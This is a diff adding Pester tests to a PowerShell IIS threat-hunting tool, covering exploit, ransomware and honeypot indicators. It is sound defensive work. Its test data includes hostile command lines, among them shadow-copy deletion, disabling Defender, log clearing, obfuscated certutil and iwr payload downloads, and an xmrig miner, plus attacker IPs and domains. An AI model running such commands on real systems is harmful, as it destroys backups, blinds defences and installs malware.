@@ -675,6 +675,7 @@ Describe 'Behavioural rules (B3 / NEM-HTTP-*)' {
     }
     It 'NEM-HTTP-007 flags a community-reported scanner User-Agent' {
         FiredIds (Rec '/' '' 'nemesiis-cve-2026-142748-weaponized') | Should -Contain 'NEM-HTTP-007'
+        FiredIds (Rec '/' '' 'nemesiis-exec') | Should -Contain 'NEM-HTTP-007'   # 360 (Sorry PoC cases)
     }
 
     # --- negative ---
@@ -1380,7 +1381,10 @@ Describe 'Implant control header in IIS logs (NEM-HTTP-008)' {
         }
     }
     BeforeEach { $script:Captured.Clear() }
-    It 'reports a logged <Field> request header, even on a plain URL' -ForEach @(@{ Field = 'X-Cmd' }, @{ Field = 'cs(X-Cmd)' }) {
+    It 'reports a logged <Field> header, even on a plain URL' -ForEach @(
+        @{ Field = 'X-Cmd' }, @{ Field = 'cs(X-Cmd)' }, @{ Field = 'X-P' }, @{ Field = 'cs(X-P)' }, @{ Field = 'X-Marker' }
+        @{ Field = 'cs(X-Marker)' }, @{ Field = 'sc(X-Marker)' }, @{ Field = 'X-NT' }, @{ Field = 'cs(X-NT)' }, @{ Field = 'sc(X-NT)' }
+    ) {
         [void](Invoke-IisLogScan -Files @(New-HdrLog $Field 'whoami') -Since ([datetime]'2026-12-01') -Staged @())
         $hit = @($Captured | Where-Object RuleId -eq 'NEM-HTTP-008')
         $hit.Count | Should -Be 1
@@ -1398,6 +1402,119 @@ Describe 'Implant control header in IIS logs (NEM-HTTP-008)' {
         Get-ImplantHeaderCoverage $true | Should -Be 'Not configured'
         [void](Invoke-IisLogScan -Files @(New-HdrLog 'cs(X-Cmd)' '-') -Since ([datetime]'2026-12-01') -Staged @())
         Get-ImplantHeaderCoverage $true | Should -Be 'Successfully inspected'
+        $script:LogFieldsSeen.Clear()
+        [void](Invoke-IisLogScan -Files @(New-HdrLog 'cs(X-P)' '-') -Since ([datetime]'2026-12-01') -Staged @())
+        Get-ImplantHeaderCoverage $true | Should -Be 'Successfully inspected'
+    }
+}
+
+Describe '360 report: Weaxor and Sorry ransomware cases' {
+    It 'carries the IPs 360 reported' {
+        foreach ($ip in '103.96.1.40', '103.96.1.50', '157.254.222.237', '111.55.75.72', '47.94.191.186', '47.76.167.113', '95.137.214.89') { $IocIPs | Should -Contain $ip }
+    }
+    It 'rates a scanner IP on shared or dynamic infrastructure as Medium / Low when it is the only match: <Text>' -ForEach @(
+        @{ Text = 'w3wp.exe -> 47.94.191.186:80'; Sev = 'Medium'; Conf = 'Low' }
+        @{ Text = 'dns 111.55.75.72'; Sev = 'Medium'; Conf = 'Low' }
+        @{ Text = 'w3wp.exe -> 103.96.1.40:443'; Sev = 'High'; Conf = 'Moderate' }
+        @{ Text = '47.76.167.113 and 103.96.1.50'; Sev = 'High'; Conf = 'Moderate' }
+    ) {
+        $r = Get-NetIocRating $Text
+        $r.Severity | Should -Be $Sev
+        $r.Confidence | Should -Be $Conf
+    }
+    It 'keeps the shared-infrastructure list equal to the Low-confidence IPs in the catalogue, each with an expiry date' {
+        $cat = @((ConvertFrom-Json ([IO.File]::ReadAllText((Join-Path (Split-Path $PSScriptRoot -Parent) 'data\indicators.json')))) | ForEach-Object { $_ })
+        $low = @($cat | Where-Object { $_.type -eq 'ipv4' -and $_.confidence -eq 'Low' -and $_.review_status -ne 'Retired' })
+        @($low.value | Sort-Object) | Should -Be @($SharedInfraIPs | Sort-Object)
+        foreach ($r in $low) { $r.PSObject.Properties.Name | Should -Contain 'expires' -Because $r.id }
+    }
+    It 'names the probe leftover <Name> as a suspicious temp file: <Hit>' -ForEach @(
+        @{ Name = 'nf54ee217e38e.txt'; Hit = $true }
+        @{ Name = 'n9d5927284cf2.txt'; Hit = $true }
+        @{ Name = 'notes.txt'; Hit = $false }
+        @{ Name = 'n1234.txt'; Hit = $false }
+        @{ Name = 'nf54ee217e38e1.txt'; Hit = $false }
+    ) {
+        $TempNameRegex | Should -Not -BeNullOrEmpty
+        $Name -match $TempNameRegex | Should -Be $Hit
+    }
+    It 'recognises a fake svchost name in System32: <Name> is <Hit>' -ForEach @(
+        @{ Name = 'svchost.Wbrqd.exe'; Hit = $true }
+        @{ Name = 'svchost.exe'; Hit = $false }
+        @{ Name = 'svchost.exe.mui'; Hit = $false }
+    ) {
+        $FakeSvchostRx | Should -Not -BeNullOrEmpty
+        $Name -match $FakeSvchostRx | Should -Be $Hit
+    }
+    It 'recognises a Weaxor-encrypted file name: <Name> is <Hit>' -ForEach @(
+        @{ Name = 'orders.mdf.wxx'; Hit = $true }
+        @{ Name = 'index.aspx.WXX'; Hit = $true }
+        @{ Name = 'archive.wxxx'; Hit = $false }
+    ) {
+        $RansomExtRx | Should -Not -BeNullOrEmpty
+        $Name -match $RansomExtRx | Should -Be $Hit
+    }
+    It 'matches ransomware preparation: <Cmd>' -ForEach @(
+        @{ Cat = 'Shadow copy / backup deletion'; Cmd = 'vssadmin.exe delete shadows /all /quiet' }
+        @{ Cat = 'Shadow copy / backup deletion'; Cmd = 'wmic shadowcopy delete' }
+        @{ Cat = 'Shadow copy / backup deletion'; Cmd = 'powershell -c "Get-WmiObject Win32_ShadowCopy | ForEach-Object { $_.Delete() }"' }
+        @{ Cat = 'Shadow copy / backup deletion'; Cmd = 'wbadmin delete catalog -quiet' }
+        @{ Cat = 'Shadow copy / backup deletion'; Cmd = 'bcdedit /set {default} recoveryenabled No' }
+        @{ Cat = 'Shadow copy / backup deletion'; Cmd = 'cipher /w:C:\' }
+        @{ Cat = 'Shadow copy / backup deletion'; Cmd = 'powershell Disable-ComputerRestore -Drive C:\' }
+        @{ Cat = 'Service / log / defence tampering'; Cmd = 'net stop MSSQLSERVER /y' }
+        @{ Cat = 'Service / log / defence tampering'; Cmd = 'sc.exe stop "SQLSERVERAGENT"' }
+        @{ Cat = 'Service / log / defence tampering'; Cmd = 'taskkill /f /im sqlservr.exe' }
+        @{ Cat = 'Service / log / defence tampering'; Cmd = 'wevtutil cl System' }
+        @{ Cat = 'Service / log / defence tampering'; Cmd = 'powershell Clear-EventLog -LogName Application' }
+        @{ Cat = 'Service / log / defence tampering'; Cmd = 'powershell Set-MpPreference -DisableRealtimeMonitoring $true' }
+        @{ Cat = 'Service / log / defence tampering'; Cmd = 'sc config WinDefend start= disabled' }
+        @{ Cat = 'Service / log / defence tampering'; Cmd = 'powercfg /setactive 8c5e7fda-e8bf-4a96-9a85-a6e23a8c635c' }
+        @{ Cat = 'Service / log / defence tampering'; Cmd = 'powercfg -s SCHEME_MIN' }
+    ) {
+        $Cmd -match $Harvest[$Cat] | Should -BeTrue
+        $HarvestRuleIds[$Cat] | Should -Be 'NEM-RANSOM-002'
+    }
+    It 'does not match routine administration: <Cmd>' -ForEach @(
+        @{ Cmd = 'vssadmin list shadows' }
+        @{ Cmd = 'net stop spooler' }
+        @{ Cmd = 'powercfg /list' }
+        @{ Cmd = 'wevtutil qe System /c:5' }
+        @{ Cmd = 'powershell Get-MpPreference' }
+        @{ Cmd = 'wbadmin get versions' }
+    ) {
+        $Harvest['Shadow copy / backup deletion'] | Should -Not -BeNullOrEmpty
+        $Cmd -match $Harvest['Shadow copy / backup deletion'] | Should -BeFalse
+        $Cmd -match $Harvest['Service / log / defence tampering'] | Should -BeFalse
+    }
+    It 'rates shadow copy deletion High from any parent, tampering High only from the web server' {
+        Get-HarvestSeverity 'Shadow copy / backup deletion' $false | Should -Be 'High'
+        Get-HarvestSeverity 'Service / log / defence tampering' $false | Should -Be 'Medium'
+        Get-HarvestSeverity 'Service / log / defence tampering' $true | Should -Be 'High'
+    }
+    It 'rates cleared event logs: <Case>' -ForEach @(
+        @{ Case = 'one log cleared'; Sev = 'Medium'; Clears = @(@{ Time = [datetime]'2026-12-10 16:01'; Log = 'Application' }) }
+        @{ Case = 'two logs within minutes'; Sev = 'High'; Clears = @(@{ Time = [datetime]'2026-12-10 16:01'; Log = 'System' }, @{ Time = [datetime]'2026-12-10 16:04'; Log = 'Application' }) }
+        @{ Case = 'the same log twice'; Sev = 'Medium'; Clears = @(@{ Time = [datetime]'2026-12-10 16:01'; Log = 'System' }, @{ Time = [datetime]'2026-12-10 16:02'; Log = 'System' }) }
+        @{ Case = 'two logs hours apart'; Sev = 'Medium'; Clears = @(@{ Time = [datetime]'2026-12-10 09:00'; Log = 'System' }, @{ Time = [datetime]'2026-12-10 16:00'; Log = 'Application' }) }
+    ) {
+        Get-LogClearSeverity @($Clears | ForEach-Object { [pscustomobject]$_ }) | Should -Be $Sev
+    }
+    It 'recognises SQL Server starting a shell (xp_cmdshell): <Image> under <Parent> is <Hit>' -ForEach @(
+        @{ Parent = 'C:\Program Files\Microsoft SQL Server\MSSQL15.MSSQLSERVER\MSSQL\Binn\sqlservr.exe'; Image = 'C:\Windows\System32\cmd.exe'; Hit = $true }
+        @{ Parent = 'C:\Program Files\Microsoft SQL Server\MSSQL16.SQLEXPRESS\MSSQL\Binn\sqlservr.exe'; Image = 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'; Hit = $true }
+        @{ Parent = 'C:\Program Files\Microsoft SQL Server\MSSQL15.MSSQLSERVER\MSSQL\Binn\sqlservr.exe'; Image = 'C:\Program Files\Microsoft SQL Server\MSSQL15.MSSQLSERVER\MSSQL\Binn\sqlceip.exe'; Hit = $false }
+        @{ Parent = 'C:\Windows\System32\inetsrv\w3wp.exe'; Image = 'C:\Windows\System32\cmd.exe'; Hit = $false }
+    ) {
+        Test-SqlShellChild $Parent $Image | Should -Be $Hit
+    }
+    It 'recognises a risky SQL Server option being switched on: <Text> is <Hit>' -ForEach @(
+        @{ Text = "Configuration option 'xp_cmdshell' changed from 0 to 1. Run the RECONFIGURE statement to install."; Hit = $true }
+        @{ Text = "Configuration option 'Ole Automation Procedures' changed from 0 to 1. Run the RECONFIGURE statement to install."; Hit = $true }
+        @{ Text = "Configuration option 'xp_cmdshell' changed from 1 to 0. Run the RECONFIGURE statement to install."; Hit = $false }
+        @{ Text = "Configuration option 'show advanced options' changed from 0 to 1. Run the RECONFIGURE statement to install."; Hit = $false }
+    ) {
+        Test-SqlRiskyOption $Text | Should -Be $Hit
     }
 }
 
@@ -1575,5 +1692,143 @@ Describe 'Version' {
         $Source | Should -Match "Version:\s+$v"
         $Source | Should -Not -Match 'Hunt v\d+\.\d+\.\d+'   # the banner prints the variable, not a second literal
         (Get-Content -LiteralPath (Join-Path $PSScriptRoot '..\CHANGELOG.md') -Raw) | Should -Match "(?m)^## \[$v\]"
+    }
+}
+
+Describe 'HoneyLabs honeypot report' {
+    BeforeAll {
+        function Rec([string]$Ua) { [pscustomobject]@{ UriStem = '/'; UriQuery = ''; UserAgent = $Ua; HttpStatus = '200' } }
+        function New-HdrLog([string]$Field, [string]$Value) {
+            $p = Join-Path $TestDrive ([guid]::NewGuid().ToString('N') + '.log')
+            [IO.File]::WriteAllLines($p, [string[]]@("#Fields: date time c-ip cs-method cs-uri-stem cs-uri-query sc-status $Field", "2026-12-11 09:00:00 198.51.100.9 GET /index.html - 200 $Value"))
+            Get-Item -LiteralPath $p
+        }
+    }
+    BeforeEach { $script:Captured.Clear() }
+
+    It 'carries the payload, C2 and exploit-sender IPs HoneyLabs saw' {
+        foreach ($ip in '45.67.86.85', '77.239.124.139', '23.148.180.192', '217.154.63.180', '87.83.64.13', '38.60.125.177', '180.210.220.54', '167.71.76.59', '85.155.15.124', '35.241.105.140') { $IocIPs | Should -Contain $ip }
+    }
+    It 'carries the dropper, file-host and mining-pool domains' {
+        foreach ($d in 'aic2.fuckapt.com', 'files.catbox.moe', 'mine.c3pool.com', 'pool.supportxmr.com') { $IocDomains | Should -Contain $d }
+    }
+    It 'carries the XMRig and HTTP-module hashes' {
+        $IocHashes.ContainsKey('0736c6871a9076b9efedb334fb7786aa34cb0d598667703e3fe680c21e30b925') | Should -BeTrue
+        $IocHashes.ContainsKey('ad90a97ca1a0e3dbd12fb7ef43447904982168fc577dbc08fa466fabe97cfe17') | Should -BeTrue
+    }
+    It 'rates <Text> as <Sev> / <Conf>' -ForEach @(
+        @{ Text = 'w3wp.exe -> 167.71.76.59:443'; Sev = 'Medium'; Conf = 'Low' }
+        @{ Text = 'dns files.catbox.moe'; Sev = 'Medium'; Conf = 'Low' }
+        @{ Text = 'w3wp.exe -> 45.67.86.85:80'; Sev = 'High'; Conf = 'Moderate' }
+        @{ Text = 'dns aic2.fuckapt.com'; Sev = 'High'; Conf = 'Moderate' }
+        @{ Text = 'svchost.exe -> mine.c3pool.com:443'; Sev = 'High'; Conf = 'Moderate' }
+    ) {
+        $r = Get-NetIocRating $Text
+        $r.Severity | Should -Be $Sev
+        $r.Confidence | Should -Be $Conf
+    }
+    It 'NEM-HTTP-007 flags the tool User-Agent <Ua>' -ForEach @(
+        @{ Ua = 'nemesiis-go' }, @{ Ua = 'nemesiis-go/1.0' }, @{ Ua = 'nemesiis-cve-2026-142748-poc' }, @{ Ua = 'nemesiis-9619' }
+        @{ Ua = 'Sploitus.agency/1.0' }, @{ Ua = 'NemesIIS-Killworld-Go/1.0' }, @{ Ua = 'Nemesis-Killworld-Go' }
+    ) {
+        @((Invoke-NemRules (Rec $Ua)).RuleId) | Should -Contain 'NEM-HTTP-007'
+    }
+    It 'NEM-HTTP-007 stays quiet for <Ua>' -ForEach @(
+        @{ Ua = 'NemesisBrowser/2.0' }, @{ Ua = 'Mozilla/5.0+(Windows+NT+10.0;+Win64;+x64)+AppleWebKit/537.36' }
+    ) {
+        @((Invoke-NemRules (Rec $Ua)).RuleId) | Should -Not -Contain 'NEM-HTTP-007'
+    }
+    It 'NEM-HTTP-008 reports a logged <Field> header' -ForEach @(
+        @{ Field = 'X-C' }, @{ Field = 'cs(X-C)' }, @{ Field = 'X-F' }, @{ Field = 'cs(X-F)' }, @{ Field = 'X-S' }, @{ Field = 'cs(X-S)' }
+        @{ Field = 'X-Implant-Token' }, @{ Field = 'cs(X-Implant-Token)' }, @{ Field = 'X-NemesIIS' }, @{ Field = 'sc(X-NemesIIS)' }
+    ) {
+        [void](Invoke-IisLogScan -Files @(New-HdrLog $Field 'k7d2x') -Since ([datetime]'2026-12-01') -Staged @())
+        @($Captured | Where-Object RuleId -eq 'NEM-HTTP-008').Count | Should -Be 1
+    }
+    It 'NEM-HTTP-008 leaves X-Token alone: applications use that name for their own tokens' {
+        [void](Invoke-IisLogScan -Files @(New-HdrLog 'cs(X-Token)' 'abc') -Since ([datetime]'2026-12-01') -Staged @())
+        @($Captured | Where-Object RuleId -eq 'NEM-HTTP-008').Count | Should -Be 0
+    }
+    It 'names <Name> as a suspicious temp file: <Hit>' -ForEach @(
+        @{ Name = 'client_console.exe'; Hit = $true }, @{ Name = 'PotatoRun.exe'; Hit = $true }, @{ Name = 'PotatoRun.exe.b64'; Hit = $true }
+        @{ Name = 'nem_probe.txt'; Hit = $true }, @{ Name = 'nn.txt'; Hit = $true }, @{ Name = 'nms659634.txt'; Hit = $true }
+        @{ Name = 'WebGrease.Ext.dll'; Hit = $true }, @{ Name = 'WebGrease.dll'; Hit = $false }, @{ Name = 'nnn.txt'; Hit = $false }
+        @{ Name = 'nms12.txt'; Hit = $false }, @{ Name = 'client_console2.exe'; Hit = $false }
+    ) {
+        $Name -match $TempNameRegex | Should -Be $Hit
+    }
+    It 'finds the command marker in <Cmd>' -ForEach @(
+        @{ Cmd = 'cmd /c echo NMS-a02aad786726,%COMPUTERNAME%,%USERNAME%,%PROCESSOR_ARCHITECTURE%' }
+        @{ Cmd = 'cmd /c echo RCEM:[%COMPUTERNAME%] & ver' }
+        @{ Cmd = 'cmd /c whoami > %TEMP%\nms659634.txt 2>&1' }
+        @{ Cmd = 'cmd /c del /f /q "C:\Windows\TEMP\nem_probe.txt"' }
+        @{ Cmd = 'powershell -c "iwr http://203.0.113.5/client_console.exe -OutFile C:\windows\temp\client_console.exe"' }
+        @{ Cmd = 'cmd /c certutil -urlcache -split -f http://203.0.113.5:8099/WebGrease.Ext.dll C:\inetpub\wwwroot\bin\WebGrease.Ext.dll' }
+        @{ Cmd = 'xmrig.exe -o 203.0.113.5:443 -u 88Qy822SRP82GzmPnGFga8D3sCKm4JkZnFAst46UEeaDaWDhdxQA8mp3G2Z3J2AU5yZmuPR6o4reBDDc2XghR6SASRve2s9 --tls' }
+    ) {
+        Test-CmdIoc $Cmd | Should -BeTrue
+    }
+    It 'sees certutil through quotes or carets cmd strips: <Cmd>' -ForEach @(
+        @{ Cmd = 'cmd /c (c"e""r""t""u""t""i""l" -"u""r""l""c""a""c""h""e" -split -f http://203.0.113.5/a.exe C:\Windows\Temp\a.exe)' }
+        @{ Cmd = 'cmd /c c^e^r^t^u^t^i^l -urlcache -f http://203.0.113.5/a.exe a.exe' }
+    ) {
+        Test-CmdIoc $Cmd | Should -BeTrue
+    }
+    It 'leaves ordinary commands alone: <Cmd>' -ForEach @(
+        @{ Cmd = 'cmd /c echo NMS-config done' }, @{ Cmd = 'cmd /c type C:\data\nn.txt' }, @{ Cmd = 'cmd /c echo "RCEM" report' }
+    ) {
+        Test-CmdIoc $Cmd | Should -BeFalse
+    }
+    It 'counts any potato tool as privilege escalation: <Cmd> is <Hit>' -ForEach @(
+        @{ Cmd = 'certutil -f -decode "C:\Windows\TEMP\PotatoRun.exe.b64" "C:\Windows\TEMP\PotatoRun.exe"'; Hit = $true }
+        @{ Cmd = 'C:\Windows\TEMP\PotatoRun.exe -cmd "whoami"'; Hit = $true }
+        @{ Cmd = 'notepad C:\recipes\potato.docx'; Hit = $false }
+    ) {
+        $Cmd -match $Harvest['Privilege escalation tools'] | Should -Be $Hit
+    }
+    It 'finds exploit code in a compiled file: <Text>' -ForEach @(
+        @{ Text = 'Response.Write("NEMESIIS-R" & "CE:" & Environment.MachineName)' }
+        @{ Text = 'Response.Write("SPLOITUS-RCE:" & tok)' }
+        @{ Text = 'GetType("System.AppContextSwitches").GetField("_useLegacyPathHandling", flags).SetValue(Nothing, -1)' }
+    ) {
+        Test-PocBytes ([Text.Encoding]::ASCII.GetBytes($Text)) | Should -BeTrue
+    }
+    It 'reports AppContextSwitches reflection in a logged URL' {
+        $line = '2026-12-11 10:49:00 10.0.0.5 GET /x/System.AppContextSwitches/_useLegacyPathHandling/default.aspx - 80 - 87.98.227.134 - 500 0 0 15'
+        $line | Should -Match $LogPatterns['VB source in the URL'].Rx
+    }
+    It 'reports a command in the c parameter: <Line> is <Hit>' -ForEach @(
+        @{ Line = '2026-12-11 11:04:00 10.0.0.5 GET /x/default.aspx c=whoami+>+%25TEMP%25nms659634.txt+2>&1 80 - 87.83.64.13 - 500 0 0 15'; Hit = $true }
+        @{ Line = '2026-12-11 11:04:00 10.0.0.5 GET /x/default.aspx a=1&c=cmd+/c+ipconfig 80 - 203.0.113.5 - 200 0 0 15'; Hit = $true }
+        @{ Line = '2026-12-11 11:04:00 10.0.0.5 GET /shop/list.aspx c=network&p=2 80 - 203.0.113.5 - 200 0 0 15'; Hit = $false }
+        @{ Line = '2026-12-11 11:04:00 10.0.0.5 GET /a.aspx abc=whoami 80 - 203.0.113.5 - 200 0 0 15'; Hit = $false }
+    ) {
+        $LogPatterns['Command in parameter c'] | Should -Not -BeNullOrEmpty
+        $Line -match $LogPatterns['Command in parameter c'].Rx | Should -Be $Hit
+        $LogPatterns['Command in parameter c'].Sev | Should -Be 'Medium'
+    }
+    It 'treats U+0085 (a Visual Basic line end) like the other line separators: <Case>' -ForEach @(
+        @{ Case = 'UTF-8 encoded'; Path = '/x%C2%85y.aspx' }
+        @{ Case = '%u encoded'; Path = '/x%u0085y.aspx' }
+        @{ Case = 'decoded'; Path = ('/x' + [char]0x85 + 'y.aspx') }
+        @{ Case = '%u encoded U+2028'; Path = '/x%u2028y.aspx' }
+    ) {
+        "2026-12-11 10:00:00 10.0.0.5 GET $Path - 80" | Should -Match $QuoteRx
+    }
+    It 'does not read a lone %85 (an ellipsis in Windows-1252) as a line separator' {
+        '2026-12-11 10:00:00 10.0.0.5 GET /a%85b.aspx - 80' | Should -Not -Match $QuoteRx
+    }
+    It 'sets HasUnicodeLineSep for an encoded U+0085' {
+        (Get-UrlFeatures '/a%C2%85b' '').HasUnicodeLineSep | Should -BeTrue
+    }
+    It 'counts ..%20/ (a space before the slash) as traversal' {
+        (Get-UrlFeatures '/x/..%20/default.aspx' '').HasTraversal | Should -BeTrue
+        (Get-UrlFeatures '/a/b..c/d' '').HasTraversal | Should -BeFalse
+    }
+    It 'recognises the ASP.NET traversal exception (Application 1309): <Hit>' -ForEach @(
+        @{ Msg = "Event code: 3005`r`nException message: Cannot use a leading .. to exit above the top directory.`r`nUser host address: 203.0.113.5"; Hit = $true }
+        @{ Msg = "Event code: 3005`r`nException message: Object reference not set to an instance of an object."; Hit = $false }
+    ) {
+        Test-LeadingDotDotError $Msg | Should -Be $Hit
     }
 }
